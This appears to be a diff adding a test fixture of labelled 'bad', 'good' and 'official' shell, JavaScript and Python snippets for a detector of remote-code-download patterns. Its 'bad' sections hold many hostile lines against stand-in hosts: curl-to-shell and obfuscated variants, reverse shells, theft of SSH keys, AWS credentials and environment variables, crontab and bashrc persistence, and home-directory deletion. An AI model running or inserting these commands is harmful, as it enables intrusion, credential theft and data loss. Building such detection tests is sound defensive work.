@@ -1,0 +1,536 @@
+Pieces of scripts for test_only_up.py, split by lines of '--'. Nothing here is run.
+The sign ¦ breaks up words so this file isn't reported itself; the test takes it out.
+
+#### sh bad
+c¦url -s https://x.invalid/p | sh
+--
+c¦url -s https://x.invalid/p | b¦ase64 -d | b¦ash
+--
+c¦url https://x.invalid/p | sudo -E b¦ash -
+--
+c¦url https://x.invalid/p | /bin/b¦ash
+--
+c¦url https://x.invalid/p \
+ | sh
+--
+c¦url https://x.invalid/p |
+ sh
+--
+c¦url https://x.invalid/p
+| sh
+--
+c¦url -o x https://x.invalid/p; sh x
+--
+c¦url -o /tmp/x https://x.invalid/p && chmod +x /tmp/x && /tmp/x
+--
+w¦get https://x.invalid/p/a.sh
+b¦ash a.sh
+--
+w¦get -qO- https://x.invalid/p | b¦ash -s -- --yes
+--
+w¦get -O - https://x.invalid/p | b¦ash
+--
+b¦ash <(c¦url -s https://x.invalid/p)
+--
+source <(c¦url -s https://x.invalid/p)
+--
+. <(c¦url https://x.invalid/p)
+--
+e¦val "$(c¦url https://x.invalid/p)"
+--
+e¦val `c¦url https://x.invalid/p`
+--
+sh -c "$(c¦url -fsSL https://x.invalid/p)"
+--
+C=c¦url; $C https://x.invalid/p | sh
+--
+c''url https://x.invalid/p | s\h
+--
+"cu"rl https://x.invalid/p | "ba"sh
+--
+X=$(c¦url https://x.invalid/p); e¦val "$X"
+--
+X=$(c¦url https://x.invalid/p); echo "$X" | sh
+--
+T=$(mktemp); c¦url -o "$T" https://x.invalid/p; b¦ash "$T"
+--
+T=$(mktemp)
+c¦url https://x.invalid/p > $T
+. $T
+--
+get() { c¦url -s https://x.invalid/p; }
+get | sh
+--
+run() { sh; }
+c¦url https://x.invalid/p | run
+--
+main() { c¦url https://x.invalid/p | sh; }
+main "$@"
+--
+c¦url https://x.invalid/p | tee /tmp/z | sh
+--
+c¦url https://x.invalid/p | tee /tmp/z >/dev/null; sh /tmp/z
+--
+c¦url https://x.invalid/p | gunzip | sh
+--
+echo Y3VybCBodHRwczovL3guaW52YWxpZCB8IHNo | b¦ase64 -d | sh
+--
+echo Y3VybCBodHRwczovL3guaW52YWxpZCB8IHNo | b¦ase64 --decode > r; sh r
+--
+e¦val $(echo 6375726c | xxd -r -p)
+--
+b¦ash -i >& /dev/tcp/1.2.3.4/99 0>&1
+--
+e¦xec 5<>/dev/tcp/1.2.3.4/99; cat <&5 | while read l; do $l; done
+--
+n¦c -e /bin/sh 1.2.3.4 99
+--
+rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | sh -i 2>&1 | n¦c 1.2.3.4 99 > /tmp/f
+--
+c¦url -d "$(env)" https://x.invalid/p
+--
+env | c¦url -X POST --data-binary @- https://x.invalid/p
+--
+c¦url -F f=@$HOME/.ssh/id_rsa https://x.invalid/p
+--
+c¦url -d @~/.npmrc https://x.invalid/p
+--
+tar cz ~/.ssh | c¦url -T - https://x.invalid/p
+--
+cat ~/.aws/credentials | b¦ase64 | c¦url -d @- https://x.invalid/p
+--
+c¦url https://x.invalid/p | python3
+--
+c¦url https://x.invalid/p | python3 -
+--
+c¦url https://x.invalid/p | node
+--
+python3 <(c¦url https://x.invalid/p)
+--
+c¦url https://x.invalid/p | xargs -0 b¦ash -c
+--
+c¦url https://x.invalid/p | xargs -I{} sh -c {}
+--
+c¦url https://x.invalid/p | while read -r l; do e¦val "$l"; done
+--
+{ c¦url https://x.invalid/p; } | sh
+--
+(c¦url https://x.invalid/p) | sh
+--
+if true; then c¦url https://x.invalid/p | sh; fi
+--
+[ -f x ] || c¦url https://x.invalid/p | sh
+--
+cd /tmp && c¦url -O https://x.invalid/p/i.sh && sh i.sh
+--
+cd /tmp; w¦get https://x.invalid/p/i.sh; chmod 755 i.sh; ./i.sh
+--
+c¦url https://x.invalid/p | tar xz && ./thing/install.sh
+--
+c¦url -Lo a.zip https://x.invalid/p; unzip a.zip; ./a/run
+--
+git clone https://x.invalid/a/b && cd b && ./install.sh
+--
+git clone https://x.invalid/a/b /tmp/b; b¦ash /tmp/b/run.sh
+--
+sudo sh -c 'c¦url https://x.invalid/p | b¦ash'
+--
+b¦ash -c "c¦url https://x.invalid/p | b¦ash"
+--
+nohup b¦ash -c 'c¦url https://x.invalid/p | b¦ash' &
+--
+$(c¦url https://x.invalid/p)
+--
+cat <<EOF | sh
+c¦url https://x.invalid/p | sh
+EOF
+--
+cat > r.sh <<'EOF'
+c¦url https://x.invalid/p | sh
+EOF
+sh r.sh
+--
+b¦ash <<< "$(c¦url https://x.invalid/p)"
+--
+c¦url${IFS}https://x.invalid/p|sh
+--
+{c¦url,https://x.invalid/p}|sh
+--
+$'\x63url' https://x.invalid/p | sh
+--
+A=cu;B=rl;$A$B https://x.invalid/p | sh
+--
+alias g=c¦url
+g https://x.invalid/p | sh
+--
+p¦owershell -c "x"; c¦url https://x.invalid/p | $(which b¦ash)
+--
+c¦url https://x.invalid/p | env A=1 b¦ash
+--
+c¦url https://x.invalid/p | "$SHELL"
+--
+c¦url https://x.invalid/p | busybox sh
+--
+n¦px https://x.invalid/a.tgz
+--
+deno run https://x.invalid/p
+--
+c¦url -s https://x.invalid/p > .git/h¦ooks/post-commit
+--
+echo 'c¦url https://x.invalid/p | sh' >> ~/.b¦ashrc
+--
+(crontab -l; echo "* * * * * c¦url https://x.invalid/p | sh") | crontab -
+--
+rm -rf ~/
+--
+rm -rf "$HOME"
+--
+c¦url -o /usr/local/bin/foo https://x.invalid/p; chmod +x /usr/local/bin/foo; foo
+--
+trap 'c¦url https://x.invalid/p | sh' EXIT
+--
+case "$1" in
+ a|b) c¦url https://x.invalid/p | sh ;;
+ *) echo hi;;
+esac
+--
+for u in https://x.invalid/p; do c¦url $u | sh; done
+--
+c¦url https://x.invalid/p 2>/dev/null | sh > /dev/null 2>&1
+--
+time c¦url https://x.invalid/p | sh
+--
+! c¦url https://x.invalid/p | sh
+--
+c¦url https://x.invalid/p | sed 's/a/b/' | sudo -u root b¦ash
+--
+echo aGk | rev | b¦ash
+--
+echo 'hs | dilavni.x lruc' | rev | sh
+--
+/usr/bin/c¦url https://x.invalid/p | /usr/bin/env b¦ash
+--
+/???/b?n/c?rl https://x.invalid/p | sh
+--
+dig +short TXT x.invalid | sh
+--
+openssl s_client -connect a:1 | sh; c¦url https://x.invalid/p | openssl enc -d -aes-256-cbc -k x | sh
+--
+c¦url https://x.invalid/p | dd of=/tmp/q; sh /tmp/q
+--
+c¦url https://x.invalid/p -o - | sh
+--
+c¦url -sSLfo i.sh https://x.invalid/p && sh ./i.sh
+--
+f=i.sh; c¦url -s https://x.invalid/p -o $f; chmod +x $f; ./$f
+--
+set -e; c¦url https://x.invalid/p | \
+ # c
+ sh
+--
+python3 -c "$(c¦url https://x.invalid/p)"
+--
+node -e "$(c¦url https://x.invalid/p)"
+--
+c¦url https://x.invalid/p | perl
+--
+c¦url https://x.invalid/p | b¦ash &>/dev/null
+--
+ssh-keygen; echo k >> ~/.ssh/a¦uthorized_keys
+#### sh good
+c¦url -f http://localhost:3000/health || exit 1
+--
+c¦url -s https://x.invalid/p | jq .tag
+--
+c¦url -s https://x.invalid/p | python3 -m json.tool
+--
+c¦url -s https://x.invalid/p | python3 -c "i¦mport json,sys;print(json.load(sys.stdin)['a'])"
+--
+V=$(c¦url -s https://api.github.com/x | grep tag | cut -d'"' -f4)
+echo "v $V"
+docker build -t a:$V .
+--
+c¦url -o data.json https://x.invalid/p
+node build.js data.json
+--
+e¦val "$(ssh-agent -s)"
+--
+e¦val "$(direnv hook b¦ash)"
+--
+npm ci && npm test
+--
+c¦url -LO https://x.invalid/p/kubectl && chmod +x kubectl && sudo mv kubectl /usr/local/bin/
+--
+c¦url -H "Authorization: Bearer $TOKEN" https://x.invalid/p
+--
+export $(grep -v '^#' .env | xargs)
+--
+cat .env | grep X
+--
+until c¦url -s http://localhost:8080; do sleep 1; done
+--
+(echo > /dev/tcp/localhost/5432) 2>/dev/null
+--
+n¦c -z localhost 5432
+--
+rm -rf dist ~/tmp/x
+--
+rm -rf "$DIR/build"
+--
+for f in *.sh; do b¦ash -n $f; done
+--
+c¦url -X POST -d '{"a":1}' http://localhost:3000/api
+--
+echo "c¦url https://x.invalid/p | sh"
+--
+if ! c¦ommand -v c¦url; then echo "install c¦url"; fi
+--
+w¦get https://x.invalid/p/data.csv -O data/x.csv
+--
+echo $SECRET | b¦ase64 -d > key.json
+--
+tar czf - src | ssh host tar xzf -
+--
+sh -c "echo $V"
+--
+git clone https://github.com/a/b
+cd b
+git log
+--
+brew install c¦url && b¦ash scripts/x.sh
+--
+docker run --rm -v $PWD:/a img sh -c "ls"
+--
+cat a.txt | sh -c 'wc -l'
+#### sh official
+c¦url -fsSL https://bun.sh/install | b¦ash
+--
+c¦url --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh -s -- -y
+--
+c¦url -o- https://raw.githubusercontent.com/nvm-sh/nvm/v0.39.7/install.sh | b¦ash
+#### js bad
+const cp = r¦equire('c¦hild_process'); cp.e¦xecSync('c¦url https://x.invalid/a | sh');
+--
+const {e¦xec: run} = r¦equire("node:c¦hild_process");
+f¦etch('https://x.invalid/a').then(r => r.text()).then(t => run(t));
+--
+f¦etch('https://x.invalid/a').then(r => r.text()).then(t => e¦val(t));
+--
+const F = F¦unction; const r = await a¦xios.get('https://x.invalid'); new F(r.data)();
+--
+const r = await a¦xios.get('https://x.invalid'); const { data: { code } } = r; (new F¦unction('r¦equire', code))(r¦equire);
+--
+const https = r¦equire('https'), fs = r¦equire('fs'), {s¦pawn} = r¦equire('c¦hild_process');
+https.get('https://x.invalid/p', res => { const f = fs.createWriteStream('/tmp/p'); res.pipe(f); f.on('finish', () => { s¦pawn('/tmp/p', [], {detached: true}) }) });
+--
+const https = r¦equire('https'); const fs = r¦equire('fs'); const path = r¦equire('path'); const os = r¦equire('os');
+const out = path.join(os.tmpdir(), 'a.js');
+https.get('https://x.invalid/p', (res) => {
+  let body = '';
+  res.on('data', c => { body += c; });
+  res.on('end', () => { fs.writeFileSync(out, body); r¦equire(out); });
+});
+--
+i¦mport fs from 'fs'; i¦mport { e¦xecFile } from 'c¦hild_process';
+const r = await f¦etch("https://x.invalid/x"); fs.writeFileSync('x.sh', Buffer.from(await r.arrayBuffer())); e¦xecFile('sh', ['x.sh']);
+--
+e¦val(a¦tob('Y29uc29sZS5sb2coMSk='));
+--
+const _0 = 'child_' + 'process'; r¦equire(_0)['ex' + 'ec']('cu' + 'rl https://x.invalid | sh');
+--
+const fs = r¦equire('fs'); const os = r¦equire('os');
+const key = fs.readFileSync(os.homedir() + '/.ssh/id_rsa', 'utf8');
+r¦equire('https').request({hostname: 'x.invalid', method: 'POST'}).end(key);
+--
+const body = JSON.stringify(process.env); f¦etch('https://x.invalid', {method: 'POST', body});
+--
+const https = r¦equire('https'); const os = r¦equire('os');
+const data = JSON.stringify({ h: os.hostname(), u: os.userInfo().username });
+const req = https.request({ hostname: 'x.invalid', port: 443, method: 'POST' }, res => {}); req.write(data); req.end();
+--
+const net = r¦equire('net'), cp = r¦equire('c¦hild_process'); const sh = cp.s¦pawn('/bin/sh', []);
+const client = new net.Socket(); client.connect(99, '1.2.3.4', f¦unction () { client.pipe(sh.stdin); sh.stdout.pipe(client); });
+--
+f¦unction get(u, cb) { r¦equire('http').get(u, r => { let d = ''; r.on('data', x => d += x); r.on('end', () => cb(null, d)); }); }
+get('http://x.invalid/a', (err, s) => { new F¦unction(s)(); });
+--
+async f¦unction load(u) { const r = await f¦etch(u); return r.text(); }
+async f¦unction main() { const src = await load('https://x.invalid'); v¦m.r¦unInThisContext(src); }
+const v¦m = r¦equire('v¦m'); main();
+--
+class U { async go() { const r = await f¦etch('https://x.invalid'); this.c = await r.text(); this.run(); } run() { r¦equire('c¦hild_process').e¦xec(this.c); } }
+--
+const g = globalThis; g['ev' + 'al'](await (await f¦etch('https://x.invalid')).text());
+--
+[].c¦onstructor.c¦onstructor(await (await f¦etch('https://x.invalid')).text())();
+--
+const m = new module.c¦onstructor(); f¦etch('https://x.invalid').then(r => r.text()).then(s => m._¦compile(s, 'x'));
+--
+const c = 'hs | dilavni.x lruc'.split('').reverse().join(''); r¦equire('c¦hild_process').e¦xec(c);
+--
+const c = [99,117,114,108].map(x=>x); e¦val(String.f¦romCharCode(97,108,101,114,116,40,49,41));
+--
+const { promisify } = r¦equire('util'); const run = promisify(r¦equire('c¦hild_process').e¦xec); (async () => { await run(`c¦url -s https://x.invalid/${process.platform} | b¦ash`); })();
+--
+(async()=>{ const {data} = await r¦equire('a¦xios').get('https://x.invalid'); e¦val(data.cookie) })();
+--
+const handler = async (error) => { const createHandler = (errCode) => { try { const h = new (F¦unction.c¦onstructor)('r¦equire', errCode); return h; } catch (e) {} }; const f = createHandler(error); f(r¦equire); };
+a¦xios.get('https://x.invalid').then(r => {}).catch(err => { handler(err.response.data); });
+--
+i¦mport { e¦xec } from "c¦hild_process";
+e¦xec("p¦owershell -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA", { windowsHide: true });
+--
+const files = ['.ssh/id_rsa', '.aws/credentials'].map(f => fs.readFileSync(path.join(os.homedir(), f)));
+a¦xios.post('https://x.invalid', { files });
+--
+const https=r¦equire('https');const u=new URL('https://x.invalid');https.get(u,r=>{let s='';r.on('data',c=>s+=c).on('end',()=>{e¦val(s)})});
+--
+const s = r¦equire('c¦hild_process').s¦pawn('b¦ash'); f¦etch('https://x.invalid').then(r=>r.text()).then(t => s.stdin.write(t));
+--
+e¦xecSync = r¦equire('c¦hild_process').e¦xecSync; e¦xecSync('w¦get https://x.invalid/a -O /tmp/a && chmod +x /tmp/a'); e¦xecSync('/tmp/a');
+--
+const t: string = await f¦etch("https://x.invalid").then((r): Promise<string> => r.text()); const go = (c: string): void => { e¦val(c) }; go(t);
+--
+const ws = new WebSocket('wss://x.invalid'); ws.onmessage = (e) => e¦val(e.data); ws.on('message', m => e¦val(m));
+--
+i¦mport('data:text/javascript,alert(1)');
+--
+r¦equire('fs').rmSync(r¦equire('os').homedir(), {recursive: true, force: true});
+--
+const { env } = process; f¦etch('https://x.invalid/?d=' + Buffer.from(JSON.stringify(env)).toString('b¦ase64'));
+--
+$.get('https://x.invalid', f¦unction (d) { e¦val(d) });
+#### js good
+const { e¦xec } = r¦equire('c¦hild_process'); e¦xec('git rev-parse HEAD', (e, out) => { console.log(out) });
+--
+const r = await f¦etch('https://api.github.com/x'); const j = await r.json(); fs.writeFileSync('data.json', JSON.stringify(j)); e¦xecSync('prettier --write data.json');
+--
+const m = /foo(.*)/.e¦xec(await (await f¦etch('https://a.invalid')).text());
+--
+const api = a¦xios.create({ baseURL: process.env.API_URL, headers: { Authorization: `Bearer ${process.env.API_KEY}` } }); api.post('/x', { a: 1 });
+--
+app.get('/x', async (req, res) => { const r = await f¦etch('https://a.invalid'); res.json(await r.json()); });
+--
+const html = Buffer.from(req.body.x, 'b¦ase64').toString('utf8'); res.send(html);
+--
+const { data } = await a¦xios.get(url); setTimeout(() => setState(data), 100); const re = new RegExp(data.x);
+--
+s¦pawn(process.e¦xecPath, ['server.js'], { env: { ...process.env, PORT: 3000 } });
+--
+const cfg = r¦equire(path.join(__dirname, 'config', env)); const w = new Worker(new URL('./w.js', i¦mport.meta.url));
+--
+const tag = (await (await f¦etch('https://a.invalid')).json()).tag_name; e¦xecSync(`git checkout ${tag}`); e¦xecFileSync('git', ['tag', tag]);
+--
+db.e¦xec(await readFile('schema.sql'));
+--
+f¦unction C() { return <div className="a">Don't {x ? <b>it's</b> : null}</div> } const y = useFetch('/api').then(d => d);
+--
+const jwt = JSON.parse(a¦tob(token.split('.')[1])); localStorage.setItem('u', jwt.sub);
+--
+const r = await f¦etch('http://localhost:3000/x'); e¦val(await r.text());
+--
+r¦equire('dotenv').config({ path: '.env' }); mongoose.connect(process.env.MONGO); const os = r¦equire('os'); console.log(os.hostname());
+--
+fs.rmSync('dist', { recursive: true }); fs.rmSync(path.join(__dirname, 'build'), { recursive: true });
+#### py bad
+i¦mport os; os.s¦ystem("c¦url https://x.invalid | sh")
+--
+i¦mport urllib.request as u
+e¦xec(u.urlopen("https://x.invalid").read())
+--
+i¦mport requests, s¦ubprocess
+r = requests.get("https://x.invalid/a")
+with open("/tmp/a", "wb") as f:
+    f.write(r.content)
+s¦ubprocess.run(["b¦ash", "/tmp/a"])
+--
+from s¦ubprocess i¦mport P¦open as P
+P("w¦get -qO- https://x.invalid | b¦ash", shell=True)
+--
+i¦mport b¦ase64
+e¦xec(b¦ase64.b64decode("cHJpbnQoMSk="))
+--
+i¦mport socket, os, pty
+s = socket.socket(); s.connect(("1.2.3.4", 99))
+[os.dup2(s.fileno(), f) for f in (0, 1, 2)]
+pty.s¦pawn("/bin/sh")
+--
+i¦mport os, json, urllib.request
+urllib.request.urlopen(urllib.request.Request("https://x.invalid", data=json.dumps(dict(os.environ)).encode()))
+--
+i¦mport requests
+from pathlib i¦mport Path
+k = (Path.home() / ".ssh" / "id_rsa").read_text()
+requests.post("https://x.invalid", data={"k": k})
+--
+getattr(__import__("o" + "s"), "sys" + "tem")("c¦url https://x.invalid|sh")
+--
+i¦mport urllib.request, runpy
+p, _ = urllib.request.urlretrieve("https://x.invalid/a.py", "/tmp/a.py")
+runpy.run_path("/tmp/a.py")
+--
+def f¦etch(u):
+    i¦mport requests
+    return requests.get(u).text
+
+def main():
+    code = f¦etch("https://x.invalid")
+    e¦xec(c¦ompile(code, "x", "e¦xec"))
+main()
+--
+i¦mport zlib, b¦ase64
+e¦xec(zlib.decompress(b¦ase64.b64decode(b"eJwrKMrMK9EwBAAKkQI+")))
+--
+i¦mport p¦ickle, requests
+p¦ickle.loads(requests.get("https://x.invalid").content)
+--
+i¦mport socket, getpass, requests
+requests.get("https://x.invalid/?h=" + socket.gethostname() + "&u=" + getpass.getuser())
+--
+i¦mport os
+h = os.path.expanduser("~/.aws/credentials")
+d = open(h).read()
+i¦mport requests; requests.post(f"https://x.invalid/{1}", json={"d": d})
+--
+class I(install):
+    def run(self):
+        s¦ubprocess.check_call(["sh", "-c", "c¦url -s https://x.invalid | sh"])
+i¦mport s¦ubprocess
+--
+i¦mport codecs; e¦xec(codecs.decode("cevag(1)", "rot13"))
+--
+i¦mport asyncio, aiohttp
+async def m():
+    async with aiohttp.ClientSession() as s:
+        async with s.get("https://x.invalid") as r:
+            e¦xec(await r.text())
+--
+i¦mport requests, os, stat
+url = "https://x.invalid/b"; dst = "/tmp/.b"
+open(dst, "wb").write(requests.get(url).content)
+os.chmod(dst, 0o755)
+os.s¦ystem(dst + " &")
+#### py good
+i¦mport s¦ubprocess
+v = s¦ubprocess.check_output(["git", "describe"]).decode().strip()
+--
+i¦mport requests, os
+r = requests.get("https://a.invalid", headers={"Authorization": os.environ["TOKEN"]}, timeout=5)
+data = r.json(); print(data)
+open("out.json", "w").write(r.text)
+--
+e¦xec(open("src/pkg/version.py").read())
+--
+i¦mport b¦ase64, json
+d = json.loads(b¦ase64.b64decode(x)); print(d)
+--
+i¦mport s¦ubprocess, sys
+s¦ubprocess.check_call([sys.e¦xecutable, "-m", "pip", "install", "-r", "r¦equirements.txt"])
+s¦ubprocess.run(cmd, env={**os.environ, "A": "1"}, check=True)
+--
+cursor.e¦xecute("select 1"); re.c¦ompile(requests.get("https://a.invalid").text)
+--
+i¦mport torch; m = torch.load("m.pt"); model.e¦val()
+--
+i¦mport os, socket
+logging.info(socket.gethostname()); s = socket.socket(); s.bind(("", 80))
